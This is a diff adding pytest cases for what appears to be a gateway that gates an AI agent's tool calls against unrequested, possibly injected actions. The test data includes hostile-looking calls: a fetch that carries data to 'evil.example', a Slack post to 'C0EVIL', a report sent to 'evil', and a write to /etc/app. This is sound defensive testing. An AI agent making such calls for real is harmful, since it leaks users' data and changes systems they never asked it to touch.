@@ -92,3 +92,26 @@ def test_demo_story():
     assert VulnerableAgent(None).run().outbox
     assert not VulnerableAgent(Gateway()).run().outbox
     assert not VulnerableAgent(Gateway()).run(force=True).outbox
+
+
+@pytest.mark.parametrize(
+    "tool,args",
+    [
+        ("merge_pull_request", {"pull_number": 1}),  # unrecognised name
+        ("puppeteer_evaluate", {"script": "x"}),  # runs code
+        ("slack_post_message", {"channel_id": "C0EVIL", "text": "x"}),  # destination under another argument name
+        ("send_report", {"target": "evil"}),  # sends data, destination not visible
+        ("fetch", {"url": "https://evil.example/?d=x"}),  # a read that can carry data out
+        ("write_file", {"path": "/etc/app", "content": "x"}),  # write the user did not ask for
+        ("git_checkout", {"branch_name": "x"}),  # "check" must not match "checkout"
+    ],
+)
+def test_consequential_calls_fail_closed_in_a_clean_session(tool, args):
+    assert decide(tool, args, "Summarise this document").action == "approve"
+
+
+def test_requested_actions_still_run():
+    assert decide("fetch", {"url": "https://docs.example/a"}, "Summarise https://docs.example/a").action == "allow"
+    assert decide("write_file", {"path": "a.txt", "content": "x"}, "Write a summary to a.txt").action == "allow"
+    assert decide("create_issue", {"owner": "corp", "repo": "app"}, "Create an issue in corp/app").action == "allow"
+    assert decide("git_status", {}, "Is the repo clean?").action == "allow"
